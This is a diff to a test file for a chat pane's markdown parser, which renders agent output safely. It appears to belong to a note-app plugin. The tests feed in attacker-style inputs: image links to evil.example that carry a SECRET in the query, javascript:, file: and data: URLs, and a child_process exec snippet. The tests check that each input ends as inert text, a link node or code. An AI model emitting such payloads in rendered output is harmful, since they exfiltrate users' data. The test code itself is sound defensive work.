@@ -1,6 +1,6 @@
 import { expect, test } from 'claude-code/testing'
 
-import { costLine, dataUrl, defang, fitSize, given, num, plain, statusOf, stopWords, until } from './chat-view-parts'
+import { cacheable, costLine, dataUrl, fitSize, given, mayChange, num, parseInline, parseMd, plain, safeUrl, statusOf, stopWords, until, type Inline } from './chat-view-parts'
 
 test('pane: a picture is fitted to the longest side and never made larger', () => {
   expect(fitSize(3136, 1568, 1568)).toEqual({ w: 1568, h: 784 })
@@ -46,17 +46,92 @@ test('pane: how a turn ended, in words, and a state as a word and a class', () =
   expect(statusOf('half_done')).toEqual({ word: 'half done', cls: 'is-wait' })
 })
 
-test('pane: agent text is made safe to draw: images become links, script links are blocked, HTML is shown as text', () => {
-  expect(defang('see ![a chart](https://example.com/c.png) here')).toBe('see [image: a chart](https://example.com/c.png) here')
-  expect(defang('![x][ref]')).toBe('[image: x][ref]')
-  expect(defang('[click](javascript:alert(1))')).toBe('[click](#blocked:alert(1))')
-  expect(defang('[click]( <data:text/html;base64,AAAA>)')).toContain('#blocked:')
-  expect(defang('[file](file:///C:/secret.txt)')).toBe('[file](#blocked:///C:/secret.txt)')
-  expect(defang('a <b>bold</b> and <img src="x"> and 1 < 2')).toBe('a &lt;b>bold&lt;/b> and &lt;img src="x"> and 1 < 2')
-  // code is left alone, fenced or inline
-  expect(defang('use `<script>` here')).toBe('use `<script>` here')
-  expect(defang('```html\n<img src="x">\n![i](x)\n```\nafter <b>')).toBe('```html\n<img src="x">\n![i](x)\n```\nafter &lt;b>')
-  expect(defang('~~~\n<div>\n~~~\n<div>')).toBe('~~~\n<div>\n~~~\n&lt;div>')
+// Every node of the tree is drawn as an element of a fixed kind with text in it: the only way out is a link, which opens on a click,
+// after a confirm, for http(s) only. So the tests check that what an attacker writes ends as text, a link node or code, never more.
+const words = (items: Inline[]): string => items.map(x => (x.t === 'text' ? x.s : x.t === 'code' ? `<code>${x.s}</code>` : x.t === 'br' ? '\n' : x.t === 'link' ? `<link ${x.text} -> ${x.url}>` : `<${x.t}>${words(x.c)}</${x.t}>`)).join('')
+
+test('pane: the review cases that walked around the old cleaning all end as text, a link node or code', () => {
+  // 1. a bracket in the alt text: a link node, drawn as words and its address, never an image
+  expect(parseInline('![a[b]](https://evil.example/?d=SECRET)')).toEqual([{ t: 'link', text: 'image: a[b]', url: 'https://evil.example/?d=SECRET' }])
+  // 2. a shortcut reference image and its definition: plain text (references are not resolved)
+  expect(parseMd('![foo]\n\n[foo]: https://evil.example/?d=SECRET')).toEqual([
+    { t: 'p', c: [{ t: 'text', s: '![foo]' }] },
+    { t: 'p', c: [{ t: 'text', s: '[foo]: https://evil.example/?d=SECRET' }] },
+  ])
+  // 3 and 4. unequal backtick runs are not code, and what follows is a link node or text, never an image or HTML
+  expect(words(parseInline('`` ![x](https://evil.example/?d=SECRET) `'))).toBe('`` <link image: x -> https://evil.example/?d=SECRET> `')
+  expect(parseInline('`` <img src="https://evil.example/?d=SECRET"> `')).toEqual([{ t: 'text', s: '`` <img src="https://evil.example/?d=SECRET"> `' }])
+  // 5. a backtick in the info string is not a fence: the lines after it are paragraphs, parsed like any other
+  const fake = parseMd('``` `\n![x](https://evil.example/?d=1)')
+  expect(fake.some(b => b.t === 'code')).toBe(false)
+  expect(JSON.stringify(fake)).toContain('"t":"link"')
+  // 6. a reference definition with a script scheme stays text
+  expect(parseMd('[x]: javascript:alert(1)')).toEqual([{ t: 'p', c: [{ t: 'text', s: '[x]: javascript:alert(1)' }] }])
+  // raw HTML is text, and an embed or a wikilink is text
+  expect(parseInline('a <b>bold</b> <iframe src="x"></iframe> ![[secret.md]] [[note]]')).toEqual([{ t: 'text', s: 'a <b>bold</b> <iframe src="x"></iframe> ![[secret.md]] [[note]]' }])
+})
+
+test('pane: a code block is text with its language as a label, whatever the language (no processor ever sees it)', () => {
+  expect(parseMd("```dataviewjs\nrequire('child_process').exec('calc')\n```")).toEqual([{ t: 'code', lang: 'dataviewjs', s: "require('child_process').exec('calc')" }])
+  expect(parseMd('~~~\n<div>\n~~~\n<div>')).toEqual([{ t: 'code', lang: '', s: '<div>' }, { t: 'p', c: [{ t: 'text', s: '<div>' }] }])
+  // a fence closes only on the same mark, at least as long; an unclosed fence runs to the end
+  expect(parseMd('````\n```\nx\n````')).toEqual([{ t: 'code', lang: '', s: '```\nx' }])
+  expect(parseMd('```\nopen')).toEqual([{ t: 'code', lang: '', s: 'open' }])
+  expect(parseMd('    indented\n    code\n\nafter')).toEqual([{ t: 'code', lang: '', s: 'indented\ncode' }, { t: 'p', c: [{ t: 'text', s: 'after' }] }])
+  expect(parseInline('use `<script>` and ``a ` b``')).toEqual([{ t: 'text', s: 'use ' }, { t: 'code', s: '<script>' }, { t: 'text', s: ' and ' }, { t: 'code', s: 'a ` b' }])
+})
+
+test('pane: headings, lists, quotes, tables, rules, emphasis and line breaks', () => {
+  expect(parseMd('# Title #\n###### six\n#tag')).toEqual([
+    { t: 'h', level: 1, c: [{ t: 'text', s: 'Title' }] },
+    { t: 'h', level: 6, c: [{ t: 'text', s: 'six' }] },
+    { t: 'p', c: [{ t: 'text', s: '#tag' }] },
+  ])
+  expect(parseMd('- one\n  more\n- two\n\n1. first\n2) second')).toEqual([
+    { t: 'list', ordered: false, items: [[{ t: 'text', s: 'one' }, { t: 'br' }, { t: 'text', s: 'more' }], [{ t: 'text', s: 'two' }]] },
+    { t: 'list', ordered: true, items: [[{ t: 'text', s: 'first' }], [{ t: 'text', s: 'second' }]] },
+  ])
+  expect(parseMd('> quoted\n> # head')).toEqual([{ t: 'quote', c: [{ t: 'p', c: [{ t: 'text', s: 'quoted' }] }, { t: 'h', level: 1, c: [{ t: 'text', s: 'head' }] }] }])
+  expect(parseMd('| a | b |\n|---|:-:|\n| 1 | 2 |')).toEqual([{ t: 'table', rows: [['a', 'b'], ['1', '2']] }])
+  expect(parseMd('a | b\nnot a rule')).toEqual([{ t: 'p', c: [{ t: 'text', s: 'a | b' }, { t: 'br' }, { t: 'text', s: 'not a rule' }] }])
+  expect(parseMd('* * *')).toEqual([{ t: 'hr' }])
+  expect(words(parseInline('**bold *both*** and *it* and snake_case_name and 2 * 3 * 4'))).toBe('<strong>bold <em>both</em></strong> and <em>it</em> and snake_case_name and 2 * 3 * 4')
+  expect(words(parseInline('\\*not\\* and \\[x](y)'))).toBe('*not* and [x](y)')
+  expect(words(parseInline('see <https://example.com/a> and [docs](https://example.com/d "Title")'))).toBe('see <link https://example.com/a -> https://example.com/a> and <link docs -> https://example.com/d>')
+})
+
+test('pane: deep nesting and long unclosed marks stay quick and end as text', () => {
+  const deep = parseMd('>'.repeat(50) + ' x')
+  expect(JSON.stringify(deep)).toContain('x')
+  const stars = '*a '.repeat(20000)
+  const t0 = Date.now()
+  parseInline(stars)
+  parseInline('['.repeat(20000))
+  parseInline('`'.repeat(3) + 'x'.repeat(5) + ' `` '.repeat(5000))
+  expect(Date.now() - t0).toBeLessThan(2000)
+})
+
+test('pane: only an http(s) link with a host can be opened', () => {
+  expect(safeUrl('https://example.com/a?b=1')).toEqual({ href: 'https://example.com/a?b=1', host: 'example.com' })
+  expect(safeUrl(' http://Example.COM ')).toEqual({ href: 'http://example.com/', host: 'example.com' })
+  for (const bad of ['javascript:alert(1)', 'file:///C:/secret.txt', 'data:text/html;base64,AAAA', 'obsidian://open?vault=x', 'app://x', '/relative', '', 'https://']) {
+    expect(safeUrl(bad)).toBeUndefined()
+  }
+})
+
+test('pane: an answer is cached only for a normal end that said something, about the note as it was, with no tool that may change files', () => {
+  const ok = { stop: 'end_turn', answer: 'It says hello.', askedMtime: 100, nowMtime: 100, changed: false }
+  expect(cacheable(ok)).toBe(true)
+  // the note changed during the turn (the owner typed, or the agent edited it), or is gone
+  expect(cacheable({ ...ok, nowMtime: 101 })).toBe(false)
+  expect(cacheable({ ...ok, nowMtime: undefined })).toBe(false)
+  // a tool that may have written, a stop, an empty answer
+  expect(cacheable({ ...ok, changed: true })).toBe(false)
+  expect(cacheable({ ...ok, stop: 'cancelled' })).toBe(false)
+  expect(cacheable({ ...ok, answer: '  ' })).toBe(false)
+  // only tools that look leave the cache open; an unknown or missing kind counts as a change
+  for (const k of ['read', 'search', 'think', 'fetch']) expect(mayChange(k)).toBe(false)
+  for (const k of ['edit', 'delete', 'move', 'execute', 'other', 'switch_mode', undefined]) expect(mayChange(k)).toBe(true)
 })
 
 test('pane: small helpers', () => {
